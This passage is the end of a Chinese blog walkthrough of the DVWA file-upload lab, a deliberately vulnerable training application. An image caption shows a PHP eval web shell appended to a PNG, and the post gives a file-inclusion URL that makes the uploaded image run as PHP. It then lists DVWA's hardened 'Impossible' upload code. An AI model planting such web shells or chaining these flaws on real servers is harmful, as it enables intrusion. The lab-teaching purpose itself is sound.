+</span></span></code></pre></td></tr></table></div></div><p><a class=post-img-view data-fancybox=gallery href=/images/blog/blog-47f67eca4a27.webp><img src=/images/blog/blog-47f67eca4a27.webp alt="屏幕截图 2024-06-23 155102" loading=lazy decoding=async width=1028 height=89></a></p><p><a class=post-img-view data-fancybox=gallery href=/images/blog/blog-5979e1768347.webp><img src=/images/blog/blog-5979e1768347.webp alt="010 Editor 里 muma.png 末尾追加 <?php @eval($_POST［'123'］);?>（红框）" loading=lazy decoding=async width=1600 height=483></a></p><p>文件上传成功</p><p><a class=post-img-view data-fancybox=gallery href=/images/blog/blog-8c31a615c4ff.webp><img src=/images/blog/blog-8c31a615c4ff.webp alt="上传 1.png 成功，提示 ../../hackable/uploads/1.png successfully uploaded!" loading=lazy decoding=async width=499 height=205></a></p><p>2、但此时2.jpg是个图像文件，无法使用蚁剑连接。我们需要将2.jpg作为php文件执行，使用文件包含漏洞( File Inclusion)，构造payload。</p><div class=highlight><div class=chroma><table class=lntable><tr><td class=lntd><pre tabindex=0 class=chroma><code><span class=lnt>1
+</span></code></pre></td><td class=lntd><pre tabindex=0 class=chroma><code class=language-gdscript3 data-lang=gdscript3><span class=line><span class=cl><span class=n>http</span><span class=p>:</span><span class=o>//</span><span class=n>dvwa</span><span class=o>/</span><span class=n>vulnerabilities</span><span class=o>/</span><span class=n>fi</span><span class=o>/</span><span class=err>?</span><span class=n>page</span><span class=o>=</span><span class=n>file</span><span class=p>:</span><span class=o>///</span><span class=n>D</span><span class=p>:</span>\<span class=n>phpstudy_pro</span>\<span class=n>WWW</span>\<span class=n>DVWA</span><span class=o>-</span><span class=n>master</span>\<span class=n>hackable</span>\<span class=n>uploads</span>\<span class=mf>1.</span><span class=n>png</span>
+</span></span></code></pre></td></tr></table></div></div><p><a class=post-img-view data-fancybox=gallery href=/images/blog/blog-27927080bb06.webp><img src=/images/blog/blog-27927080bb06.webp alt="用 file:/// 包含上传的 1.png，页面输出一堆乱码，说明 PHP 被当文本读取" loading=lazy decoding=async width=1600 height=490></a></p><h2 id=impossible>Impossible<a hidden class=anchor aria-hidden=true href=#impossible>#</a></h2><div class=highlight><div class=chroma><table class=lntable><tr><td class=lntd><pre tabindex=0 class=chroma><code><span class=lnt> 1
+</span><span class=lnt> 2
+</span><span class=lnt> 3
+</span><span class=lnt> 4
+</span><span class=lnt> 5
+</span><span class=lnt> 6
+</span><span class=lnt> 7
+</span><span class=lnt> 8
+</span><span class=lnt> 9
+</span><span class=lnt>10
+</span><span class=lnt>11
+</span><span class=lnt>12
+</span><span class=lnt>13
+</span><span class=lnt>14
+</span><span class=lnt>15
+</span><span class=lnt>16
+</span><span class=lnt>17
+</span><span class=lnt>18
+</span><span class=lnt>19
+</span><span class=lnt>20
+</span><span class=lnt>21
+</span><span class=lnt>22
+</span><span class=lnt>23
+</span><span class=lnt>24
+</span><span class=lnt>25
+</span><span class=lnt>26
+</span><span class=lnt>27
+</span><span class=lnt>28
+</span><span class=lnt>29
+</span><span class=lnt>30
+</span><span class=lnt>31
+</span><span class=lnt>32
+</span><span class=lnt>33
+</span><span class=lnt>34
+</span><span class=lnt>35
+</span><span class=lnt>36
+</span><span class=lnt>37
+</span><span class=lnt>38
+</span><span class=lnt>39
+</span><span class=lnt>40
+</span><span class=lnt>41
+</span><span class=lnt>42
+</span><span class=lnt>43
+</span><span class=lnt>44
+</span><span class=lnt>45
+</span><span class=lnt>46
+</span><span class=lnt>47
+</span><span class=lnt>48
+</span><span class=lnt>49
+</span><span class=lnt>50
+</span><span class=lnt>51
+</span><span class=lnt>52
+</span><span class=lnt>53
+</span><span class=lnt>54
+</span><span class=lnt>55
+</span><span class=lnt>56
+</span><span class=lnt>57
+</span><span class=lnt>58
+</span><span class=lnt>59
+</span><span class=lnt>60
+</span><span class=lnt>61
+</span><span class=lnt>62
+</span></code></pre></td><td class=lntd><pre tabindex=0 class=chroma><code class=language-php data-lang=php><span class=line><span class=cl><span class=o>&lt;?</span><span class=nx>php</span>
+</span></span><span class=line><span class=cl>
+</span></span><span class=line><span class=cl><span class=k>if</span><span class=p>(</span> <span class=nx>isset</span><span class=p>(</span> <span class=nv>$_POST</span><span class=p>[</span> <span class=s1>&#39;Upload&#39;</span> <span class=p>]</span> <span class=p>)</span> <span class=p>)</span> <span class=p>{</span>
+</span></span><span class=line><span class=cl>	<span class=c1>// Check Anti-CSRF token
+</span></span></span><span class=line><span class=cl>	<span class=nx>checkToken</span><span class=p>(</span> <span class=nv>$_REQUEST</span><span class=p>[</span> <span class=s1>&#39;user_token&#39;</span> <span class=p>],</span> <span class=nv>$_SESSION</span><span class=p>[</span> <span class=s1>&#39;session_token&#39;</span> <span class=p>],</span> <span class=s1>&#39;index.php&#39;</span> <span class=p>);</span>
+</span></span><span class=line><span class=cl>
+</span></span><span class=line><span class=cl>
+</span></span><span class=line><span class=cl>	<span class=c1>// File information
+</span></span></span><span class=line><span class=cl>	<span class=nv>$uploaded_name</span> <span class=o>=</span> <span class=nv>$_FILES</span><span class=p>[</span> <span class=s1>&#39;uploaded&#39;</span> <span class=p>][</span> <span class=s1>&#39;name&#39;</span> <span class=p>];</span>
+</span></span><span class=line><span class=cl>	<span class=nv>$uploaded_ext</span>  <span class=o>=</span> <span class=nx>substr</span><span class=p>(</span> <span class=nv>$uploaded_name</span><span class=p>,</span> <span class=nx>strrpos</span><span class=p>(</span> <span class=nv>$uploaded_name</span><span class=p>,</span> <span class=s1>&#39;.&#39;</span> <span class=p>)</span> <span class=o>+</span> <span class=mi>1</span><span class=p>);</span>
+</span></span><span class=line><span class=cl>	<span class=nv>$uploaded_size</span> <span class=o>=</span> <span class=nv>$_FILES</span><span class=p>[</span> <span class=s1>&#39;uploaded&#39;</span> <span class=p>][</span> <span class=s1>&#39;size&#39;</span> <span class=p>];</span>
+</span></span><span class=line><span class=cl>	<span class=nv>$uploaded_type</span> <span class=o>=</span> <span class=nv>$_FILES</span><span class=p>[</span> <span class=s1>&#39;uploaded&#39;</span> <span class=p>][</span> <span class=s1>&#39;type&#39;</span> <span class=p>];</span>
+</span></span><span class=line><span class=cl>	<span class=nv>$uploaded_tmp</span>  <span class=o>=</span> <span class=nv>$_FILES</span><span class=p>[</span> <span class=s1>&#39;uploaded&#39;</span> <span class=p>][</span> <span class=s1>&#39;tmp_name&#39;</span> <span class=p>];</span>
+</span></span><span class=line><span class=cl>
+</span></span><span class=line><span class=cl>	<span class=c1>// Where are we going to be writing to?
+</span></span></span><span class=line><span class=cl>	<span class=nv>$target_path</span>   <span class=o>=</span> <span class=nx>DVWA_WEB_PAGE_TO_ROOT</span> <span class=o>.</span> <span class=s1>&#39;hackable/uploads/&#39;</span><span class=p>;</span>
+</span></span><span class=line><span class=cl>	<span class=c1>//$target_file   = basename( $uploaded_name, &#39;.&#39; . $uploaded_ext ) . &#39;-&#39;;
+</span></span></span><span class=line><span class=cl>	<span class=nv>$target_file</span>   <span class=o>=</span>  <span class=nx>md5</span><span class=p>(</span> <span class=nx>uniqid</span><span class=p>()</span> <span class=o>.</span> <span class=nv>$uploaded_name</span> <span class=p>)</span> <span class=o>.</span> <span class=s1>&#39;.&#39;</span> <span class=o>.</span> <span class=nv>$uploaded_ext</span><span class=p>;</span>
+</span></span><span class=line><span class=cl>	<span class=nv>$temp_file</span>     <span class=o>=</span> <span class=p>(</span> <span class=p>(</span> <span class=nx>ini_get</span><span class=p>(</span> <span class=s1>&#39;upload_tmp_dir&#39;</span> <span class=p>)</span> <span class=o>==</span> <span class=s1>&#39;&#39;</span> <span class=p>)</span> <span class=o>?</span> <span class=p>(</span> <span class=nx>sys_get_temp_dir</span><span class=p>()</span> <span class=p>)</span> <span class=o>:</span> <span class=p>(</span> <span class=nx>ini_get</span><span class=p>(</span> <span class=s1>&#39;upload_tmp_dir&#39;</span> <span class=p>)</span> <span class=p>)</span> <span class=p>);</span>
+</span></span><span class=line><span class=cl>	<span class=nv>$temp_file</span>    <span class=o>.=</span> <span class=nx>DIRECTORY_SEPARATOR</span> <span class=o>.</span> <span class=nx>md5</span><span class=p>(</span> <span class=nx>uniqid</span><span class=p>()</span> <span class=o>.</span> <span class=nv>$uploaded_name</span> <span class=p>)</span> <span class=o>.</span> <span class=s1>&#39;.&#39;</span> <span class=o>.</span> <span class=nv>$uploaded_ext</span><span class=p>;</span>
+</span></span><span class=line><span class=cl>
+</span></span><span class=line><span class=cl>	<span class=c1>// Is it an image?
+</span></span></span><span class=line><span class=cl>	<span class=k>if</span><span class=p>(</span> <span class=p>(</span> <span class=nx>strtolower</span><span class=p>(</span> <span class=nv>$uploaded_ext</span> <span class=p>)</span> <span class=o>==</span> <span class=s1>&#39;jpg&#39;</span> <span class=o>||</span> <span class=nx>strtolower</span><span class=p>(</span> <span class=nv>$uploaded_ext</span> <span class=p>)</span> <span class=o>==</span> <span class=s1>&#39;jpeg&#39;</span> <span class=o>||</span> <span class=nx>strtolower</span><span class=p>(</span> <span class=nv>$uploaded_ext</span> <span class=p>)</span> <span class=o>==</span> <span class=s1>&#39;png&#39;</span> <span class=p>)</span> <span class=o>&amp;&amp;</span>
+</span></span><span class=line><span class=cl>		<span class=p>(</span> <span class=nv>$uploaded_size</span> <span class=o>&lt;</span> <span class=mi>100000</span> <span class=p>)</span> <span class=o>&amp;&amp;</span>
+</span></span><span class=line><span class=cl>		<span class=p>(</span> <span class=nv>$uploaded_type</span> <span class=o>==</span> <span class=s1>&#39;image/jpeg&#39;</span> <span class=o>||</span> <span class=nv>$uploaded_type</span> <span class=o>==</span> <span class=s1>&#39;image/png&#39;</span> <span class=p>)</span> <span class=o>&amp;&amp;</span>
+</span></span><span class=line><span class=cl>		<span class=nx>getimagesize</span><span class=p>(</span> <span class=nv>$uploaded_tmp</span> <span class=p>)</span> <span class=p>)</span> <span class=p>{</span>
+</span></span><span class=line><span class=cl>
+</span></span><span class=line><span class=cl>		<span class=c1>// Strip any metadata, by re-encoding image (Note, using php-Imagick is recommended over php-GD)
+</span></span></span><span class=line><span class=cl>		<span class=k>if</span><span class=p>(</span> <span class=nv>$uploaded_type</span> <span class=o>==</span> <span class=s1>&#39;image/jpeg&#39;</span> <span class=p>)</span> <span class=p>{</span>
+</span></span><span class=line><span class=cl>			<span class=nv>$img</span> <span class=o>=</span> <span class=nx>imagecreatefromjpeg</span><span class=p>(</span> <span class=nv>$uploaded_tmp</span> <span class=p>);</span>
+</span></span><span class=line><span class=cl>			<span class=nx>imagejpeg</span><span class=p>(</span> <span class=nv>$img</span><span class=p>,</span> <span class=nv>$temp_file</span><span class=p>,</span> <span class=mi>100</span><span class=p>);</span>
+</span></span><span class=line><span class=cl>		<span class=p>}</span>
+</span></span><span class=line><span class=cl>		<span class=k>else</span> <span class=p>{</span>
+</span></span><span class=line><span class=cl>			<span class=nv>$img</span> <span class=o>=</span> <span class=nx>imagecreatefrompng</span><span class=p>(</span> <span class=nv>$uploaded_tmp</span> <span class=p>);</span>
+</span></span><span class=line><span class=cl>			<span class=nx>imagepng</span><span class=p>(</span> <span class=nv>$img</span><span class=p>,</span> <span class=nv>$temp_file</span><span class=p>,</span> <span class=mi>9</span><span class=p>);</span>
+</span></span><span class=line><span class=cl>		<span class=p>}</span>
+</span></span><span class=line><span class=cl>		<span class=nx>imagedestroy</span><span class=p>(</span> <span class=nv>$img</span> <span class=p>);</span>
+</span></span><span class=line><span class=cl>
+</span></span><span class=line><span class=cl>		<span class=c1>// Can we move the file to the web root from the temp folder?
+</span></span></span><span class=line><span class=cl>		<span class=k>if</span><span class=p>(</span> <span class=nx>rename</span><span class=p>(</span> <span class=nv>$temp_file</span><span class=p>,</span> <span class=p>(</span> <span class=nx>getcwd</span><span class=p>()</span> <span class=o>.</span> <span class=nx>DIRECTORY_SEPARATOR</span> <span class=o>.</span> <span class=nv>$target_path</span> <span class=o>.</span> <span class=nv>$target_file</span> <span class=p>)</span> <span class=p>)</span> <span class=p>)</span> <span class=p>{</span>
+</span></span><span class=line><span class=cl>			<span class=c1>// Yes!
+</span></span></span><span class=line><span class=cl>			<span class=nv>$html</span> <span class=o>.=</span> <span class=s2>&#34;&lt;pre&gt;&lt;a href=&#39;</span><span class=si>${</span><span class=nv>target_path}${target_file}&#39;&gt;${target_file</span><span class=si>}</span><span class=s2>&lt;/a&gt; succesfully uploaded!&lt;/pre&gt;&#34;</span><span class=p>;</span>
+</span></span><span class=line><span class=cl>		<span class=p>}</span>
+</span></span><span class=line><span class=cl>		<span class=k>else</span> <span class=p>{</span>
+</span></span><span class=line><span class=cl>			<span class=c1>// No
+</span></span></span><span class=line><span class=cl>			<span class=nv>$html</span> <span class=o>.=</span> <span class=s1>&#39;&lt;pre&gt;Your image was not uploaded.&lt;/pre&gt;&#39;</span><span class=p>;</span>
+</span></span><span class=line><span class=cl>		<span class=p>}</span>
+</span></span><span class=line><span class=cl>
+</span></span><span class=line><span class=cl>		<span class=c1>// Delete any temp files
+</span></span></span><span class=line><span class=cl>		<span class=k>if</span><span class=p>(</span> <span class=nx>file_exists</span><span class=p>(</span> <span class=nv>$temp_file</span> <span class=p>)</span> <span class=p>)</span>
+</span></span><span class=line><span class=cl>			<span class=nx>unlink</span><span class=p>(</span> <span class=nv>$temp_file</span> <span class=p>);</span>
+</span></span><span class=line><span class=cl>	<span class=p>}</span>
+</span></span><span class=line><span class=cl>	<span class=k>else</span> <span class=p>{</span>
+</span></span><span class=line><span class=cl>		<span class=c1>// Invalid file
+</span></span></span><span class=line><span class=cl>		<span class=nv>$html</span> <span class=o>.=</span> <span class=s1>&#39;&lt;pre&gt;Your image was not uploaded. We can only accept JPEG or PNG images.&lt;/pre&gt;&#39;</span><span class=p>;</span>
+</span></span><span class=line><span class=cl>	<span class=p>}</span>
+</span></span><span class=line><span class=cl><span class=p>}</span>
+</span></span><span class=line><span class=cl>
+</span></span><span class=line><span class=cl><span class=c1>// Generate Anti-CSRF token
+</span></span></span><span class=line><span class=cl><span class=nx>generateSessionToken</span><span class=p>();</span>
+</span></span><span class=line><span class=cl>
+</span></span><span class=line><span class=cl><span class=cp>?&gt;</span><span class=err>
+</span></span></span></code></pre></td></tr></table></div></div></div><footer class=post-footer><ul class=post-tags><li><a href=https://yuexuan521.github.io/zh/tags/web%E5%AE%89%E5%85%A8/>Web安全</a></li><li><a href=https://yuexuan521.github.io/zh/tags/%E7%BD%91%E7%BB%9C%E5%AE%89%E5%85%A8/>网络安全</a></li><li><a href=https://yuexuan521.github.io/zh/tags/dvwa/>DVWA</a></li><li><a href=https://yuexuan521.github.io/zh/tags/%E9%9D%B6%E5%9C%BA/>靶场</a></li></ul><nav class=paginav><a class=prev href=https://yuexuan521.github.io/zh/posts/buuctf-mrctf2020%E5%8F%A4%E5%85%B8%E5%AF%86%E7%A0%81%E7%9F%A5%E5%A4%9A%E5%B0%91-1/><span class=title>« 上一页</span><br><span>BUUCTF [MRCTF2020]古典密码知多少 1</span>
+</a><a class=next href=https://yuexuan521.github.io/zh/posts/misc-_-%E7%9B%B8%E5%BD%93%E4%BA%8E%E7%AD%BE%E5%88%B0-%E7%AC%AC%E4%BA%8C%E5%B1%8A%E5%A5%87%E5%AE%89%E4%BF%A1%E6%9D%AF%E7%BD%91%E7%BB%9C%E5%AE%89%E5%85%A8%E6%8A%80%E8%83%BD%E7%AB%9E%E8%B5%9B/><span class=title>下一页 »</span><br><span>Misc | 相当于签到 第二届“奇安信”杯网络安全技能竞赛</span></a></nav><ul class=share-buttons><li><a target=_blank rel="noopener noreferrer" aria-label="share 网络安全 DVWA通关指南 DVWA File Upload（文件上传） on x" href="https://x.com/intent/tweet/?text=%e7%bd%91%e7%bb%9c%e5%ae%89%e5%85%a8%20DVWA%e9%80%9a%e5%85%b3%e6%8c%87%e5%8d%97%20DVWA%20File%20Upload%ef%bc%88%e6%96%87%e4%bb%b6%e4%b8%8a%e4%bc%a0%ef%bc%89&amp;url=https%3a%2f%2fyuexuan521.github.io%2fzh%2fposts%2f%25E7%25BD%2591%25E7%25BB%259C%25E5%25AE%2589%25E5%2585%25A8-dvwa%25E9%2580%259A%25E5%2585%25B3%25E6%258C%2587%25E5%258D%2597-dvwa-file-upload%25E6%2596%2587%25E4%25BB%25B6%25E4%25B8%258A%25E4%25BC%25A0%2f&amp;hashtags=Web%e5%ae%89%e5%85%a8%2c%e7%bd%91%e7%bb%9c%e5%ae%89%e5%85%a8%2cDVWA%2c%e9%9d%b6%e5%9c%ba"><svg viewBox="0 0 512 512" height="30" width="30" fill="currentColor"><path d="M512 62.554V449.446C512 483.97 483.97 512 449.446 512H62.554C28.03 512 0 483.97.0 449.446V62.554C0 28.03 28.029.0 62.554.0H449.446C483.971.0 512 28.03 512 62.554zM269.951 190.75 182.567 75.216H56L207.216 272.95 63.9 436.783h61.366L235.9 310.383l96.667 126.4H456L298.367 228.367l134-153.151H371.033zM127.633 110h36.468l219.38 290.065H349.5z"/></svg></a></li><li><a target=_blank rel="noopener noreferrer" aria-label="share 网络安全 DVWA通关指南 DVWA File Upload（文件上传） on telegram" href="https://telegram.me/share/url?text=%e7%bd%91%e7%bb%9c%e5%ae%89%e5%85%a8%20DVWA%e9%80%9a%e5%85%b3%e6%8c%87%e5%8d%97%20DVWA%20File%20Upload%ef%bc%88%e6%96%87%e4%bb%b6%e4%b8%8a%e4%bc%a0%ef%bc%89&amp;url=https%3a%2f%2fyuexuan521.github.io%2fzh%2fposts%2f%25E7%25BD%2591%25E7%25BB%259C%25E5%25AE%2589%25E5%2585%25A8-dvwa%25E9%2580%259A%25E5%2585%25B3%25E6%258C%2587%25E5%258D%2597-dvwa-file-upload%25E6%2596%2587%25E4%25BB%25B6%25E4%25B8%258A%25E4%25BC%25A0%2f"><svg viewBox="2 2 28 28" height="30" width="30" fill="currentColor"><path d="M26.49 29.86H5.5a3.37 3.37.0 01-2.47-1 3.35 3.35.0 01-1-2.47V5.48A3.36 3.36.0 013 3 3.37 3.37.0 015.5 2h21A3.38 3.38.0 0129 3a3.36 3.36.0 011 2.46V26.37a3.35 3.35.0 01-1 2.47 3.38 3.38.0 01-2.51 1.02zm-5.38-6.71a.79.79.0 00.85-.66L24.73 9.24a.55.55.0 00-.18-.46.62.62.0 00-.41-.17q-.08.0-16.53 6.11a.59.59.0 00-.41.59.57.57.0 00.43.52l4 1.24 1.61 4.83a.62.62.0 00.63.43.56.56.0 00.4-.17L16.54 20l4.09 3A.9.9.0 0021.11 23.15zM13.8 20.71l-1.21-4q8.72-5.55 8.78-5.55c.15.0.23.0.23.16a.18.18.0 010 .06s-2.51 2.3-7.52 6.8z"/></svg></a></li></ul><div class=post-license><span>© 2024 YueXuan</span>
+<span class=post-license-sep>·</span>
+<a href=https://creativecommons.org/licenses/by-nc-sa/4.0/deed.zh-hans rel="license noreferrer" target=_blank>CC BY-NC-SA 4.0</a>
+<span class=post-license-sep>·</span>
+<a href=/zh/copyright/>版权与许可说明</a></div></footer><section><h2>评论</h2><div id=comments-giscus></div></section><script>function getPaperModTheme(){return document.body.classList.contains("dark")?"dark":"light"}function updateGiscusTheme(){const e=document.querySelector("iframe.giscus-frame"),t=getPaperModTheme();if(!e){console.warn("[Giscus] 未找到 iframe，跳过主题切换");return}console.log(`[Giscus] 正在切换主题为: ${t}`),e.contentWindow.postMessage({giscus:{setConfig:{theme:t}}},"https://giscus.app")}function loadGiscus(){const t=document.getElementById("comments-giscus");if(!t||t.hasAttribute("data-giscus-loaded"))return;const n="zh"=="zh",s=getPaperModTheme(),e=document.createElement("script");e.src="https://giscus.app/client.js",e.setAttribute("data-repo","yuexuan521/Comment"),e.setAttribute("data-repo-id","R_kgDOQerVlg"),e.setAttribute("data-category","General"),e.setAttribute("data-category-id","DIC_kwDOQerVls4CzJw8"),e.setAttribute("data-mapping","pathname"),e.setAttribute("data-strict","0"),e.setAttribute("data-reactions-enabled","1"),e.setAttribute("data-emit-metadata","0"),e.setAttribute("data-input-position","bottom"),e.setAttribute("data-theme",s),e.setAttribute("data-lang",n?"zh-CN":"en"),e.setAttribute("crossorigin","anonymous"),e.setAttribute("async","true"),t.appendChild(e),t.setAttribute("data-giscus-loaded","true")}loadGiscus();const toggleBtn=document.querySelector("#theme-toggle");toggleBtn&&toggleBtn.addEventListener("click",()=>{setTimeout(updateGiscusTheme,200)});const observer=new MutationObserver(e=>{e.forEach(e=>{e.type==="attributes"&&e.attributeName==="class"&&updateGiscusTheme()})});observer.observe(document.body,{attributes:!0,attributeFilter:["class"]})</script></article></main><footer class=footer><div class=footer-line><span>&copy; 2026 YueXuan</span>
+<span class=footer-dot>·</span>
+<a href=https://yuexuan521.github.io/zh/index.xml>RSS</a>
+<span class=footer-dot>·</span>
+<a href=/zh/about_me_zh/>关于</a>
+<span class=footer-dot>·</span>
+<a href=https://github.com/yuexuan521 rel="noopener noreferrer" target=_blank>GitHub</a>
+<span class=footer-dot>·</span>
+<a href=/zh/copyright/>版权</a></div><div class="footer-line footer-meta"><span>Powered by
+<a href=https://gohugo.io/ rel="noopener noreferrer" target=_blank>Hugo</a> &
+<a href=https://github.com/adityatelange/hugo-PaperMod/ rel=noopener target=_blank>PaperMod</a>
+</span><span class=footer-dot>·</span>
+<a href=https://github.com/yuexuan521/yuexuan521.github.io rel="noopener noreferrer" target=_blank>源码</a>
+<span class=footer-dot>·</span>
+<span>GPLv3</span>
+<span class=footer-dot>·</span>
+<a href=https://creativecommons.org/licenses/by-nc-sa/4.0/deed.zh-hans rel="license noreferrer" target=_blank>内容 CC BY-NC-SA 4.0</a></div></footer><a href=#top aria-label="go to top" title="Go to Top (Alt + G)" class=top-link id=top-link accesskey=g><svg viewBox="0 0 12 6" fill="currentColor"><path d="M12 6H0l6-6z"/></svg>
+</a><script>(function(e,t){var s=document,o="script",n=s.createElement(o),i=s.getElementsByTagName(o)[0];n.src=e,t&&n.addEventListener("load",function(e){t(e)}),i.parentNode.insertBefore(n,i)})("/js/pangu.min.1789901eb89d798a60ffba0a06917810863e1c18317f342962a70ce1edfe02d3.js",function(){pangu.spacingPage()})</script><script id=ctf-flag type=text/plain style=display:none>
+   _    _      _ _       _   _ _     _     _              
+  | |  | |    | | |     | | | (_)   | |   | |             
+  | |__| | ___| | | ___ | |_| |_ ___| |__ | | ___   __ _  
+  |  __  |/ _ \ | |/ _ \| __| | / __| '_ \| |/ _ \ / _` | 
+  | |  | |  __/ | | (_) | |_| | \__ \ |_) | | (_) | (_| | 
+  |_|  |_|\___|_|_|\___/ \__|_|_|___/_.__/|_|\___/ \__, | 
+                                                    __/ | 
+                                                   |___/  
+  
+  Hey, Security Researcher! 👋
+  
+  Here is your flag: 
+  FLAG{Welcome_to_Yuexuans_Cyber_Space_0x1}
+  
+  (Check the Console F12 for more fun)
+</script><script>(function(){var e="font-size: 20px; font-weight: bold; color: #00ff41; text-shadow: 0 0 5px rgba(0,255,65,0.5); font-family: monospace;",t="color: #bc13fe; font-size: 14px; font-family: monospace;",o="color: #00bfff; font-size: 12px; text-decoration: underline;",n="🔒 SYSTEM TERMINAL ACCESS GRANTED",s=`
+正在建立安全连接...
+连接成功。
+
+欢迎来到 YueXuan521 的数字领地。
+如果你发现了漏洞，请务必手下留情并邮件告知。
+
+Email: yuexuan521@gmail.com`;console.log(`%c
+    /\\_/\\  
+   ( o.o ) 
+    > ^ <
+   Security
+        `,"color: #f1fa8c; font-weight: bold;"),console.log("%c"+n,e),console.log("%c"+s,t)})()</script><script>(function(){"use strict";var t,n,s,o,i,a,e=document.querySelector(".dropdown");e&&(t=e.querySelector(".dropdown-toggle"),s=e.querySelector(".dropdown-content"),t&&s&&(n=function(n){e.classList.toggle("is-open",n),t.setAttribute("aria-expanded",n?"true":"false")},t.addEventListener("click",function(t){var s=window.matchMedia("(hover: hover) and (pointer: fine)").matches;if(s)return;e.classList.contains("is-open")||(t.preventDefault(),n(!0))}),s.addEventListener("click",function(e){e.target.closest("a")&&n(!1)}),document.addEventListener("click",function(t){e.contains(t.target)||n(!1)}),document.addEventListener("keydown",function(s){s.key==="Escape"&&e.classList.contains("is-open")&&(n(!1),t.focus())}))),o=document.querySelector(".toc details"),o&&window.matchMedia("(min-width: 1240px)").matches&&(o.open=!0),i=document.querySelector(".skip-link"),a=document.getElementById("main"),i&&a&&i.addEventListener("click",function(){a.focus()})})()</script><script>(function(){"use strict";var e,t,s,o=document.getElementById("searchbox"),n=document.getElementById("searchResults");if(!o||!n)return;if(e=document.createElement("p"),e.className="search-status",e.setAttribute("role","status"),e.setAttribute("aria-live","polite"),e.textContent="正在载入检索索引（约 2 MB），首次搜索请稍候…",o.insertBefore(e,n),t=!1,s=function(){if(t)return;t=!0,e.classList.remove("is-visible"),setTimeout(function(){e.remove()},250)},window.PerformanceObserver)try{new PerformanceObserver(function(e){e.getEntries().forEach(function(e){e.name.indexOf("index.json")!==-1&&s()})}).observe({type:"resource",buffered:!0})}catch{}new MutationObserver(function(){n.children.length&&s()}).observe(n,{childList:!0}),setTimeout(function(){t||e.classList.add("is-visible")},800),setTimeout(function(){t||(e.textContent="索引仍在载入，网络较慢时可以稍等片刻…")},12e3)})()</script><script>(function(){var e=document.querySelector(".nav"),t=document.querySelector(".menu-toggle");if(!e||!t)return;function n(n){e.classList.toggle("menu-open",n),t.setAttribute("aria-expanded",n?"true":"false"),t.setAttribute("aria-label",n?"关闭导航菜单":"打开导航菜单")}t.addEventListener("click",function(t){t.preventDefault(),n(!e.classList.contains("menu-open"))}),e.querySelectorAll("#menu a:not(.dropdown-toggle)").forEach(function(e){e.addEventListener("click",function(){n(!1)})}),document.addEventListener("click",function(t){e.classList.contains("menu-open")&&!e.contains(t.target)&&n(!1)}),document.addEventListener("keydown",function(s){s.key==="Escape"&&e.classList.contains("menu-open")&&(n(!1),t.focus())}),window.addEventListener("resize",function(){window.innerWidth>680&&e.classList.contains("menu-open")&&n(!1)})})()</script><script>let menu=document.getElementById("menu");if(menu){const e=localStorage.getItem("menu-scroll-position");e&&(menu.scrollLeft=parseInt(e,10)),menu.onscroll=function(){localStorage.setItem("menu-scroll-position",menu.scrollLeft)}}document.querySelectorAll('a[href^="#"]').forEach(e=>{e.addEventListener("click",function(e){e.preventDefault();var t=this.getAttribute("href").substr(1);window.matchMedia("(prefers-reduced-motion: reduce)").matches?document.querySelector(`[id='${decodeURIComponent(t)}']`).scrollIntoView():document.querySelector(`[id='${decodeURIComponent(t)}']`).scrollIntoView({behavior:"smooth"}),t==="top"?history.replaceState(null,null," "):history.pushState(null,null,`#${t}`)})})</script><script>var mybutton=document.getElementById("top-link");window.onscroll=function(){document.body.scrollTop>800||document.documentElement.scrollTop>800?(mybutton.style.visibility="visible",mybutton.style.opacity="1"):(mybutton.style.visibility="hidden",mybutton.style.opacity="0")}</script><script>document.getElementById("theme-toggle").addEventListener("click",()=>{const e=document.querySelector("html");e.dataset.theme==="dark"?(e.dataset.theme="light",localStorage.setItem("pref-theme","light")):(e.dataset.theme="dark",localStorage.setItem("pref-theme","dark"))})</script><script>document.querySelectorAll("pre > code").forEach(e=>{const n=e.parentNode.parentNode,t=document.createElement("button");t.classList.add("copy-code"),t.innerHTML="复制";function s(){t.innerHTML="已复制！",setTimeout(()=>{t.innerHTML="复制"},2e3)}t.addEventListener("click",t=>{if("clipboard"in navigator){navigator.clipboard.writeText(e.textContent),s();return}const n=document.createRange();n.selectNodeContents(e);const o=window.getSelection();o.removeAllRanges(),o.addRange(n);try{document.execCommand("copy"),s()}catch{}o.removeRange(n)}),n.classList.contains("highlight")?n.appendChild(t):n.parentNode.firstChild==n||(e.parentNode.parentNode.parentNode.parentNode.parentNode.nodeName=="TABLE"?e.parentNode.parentNode.parentNode.parentNode.parentNode.appendChild(t):e.parentNode.appendChild(t))})</script></body></html>
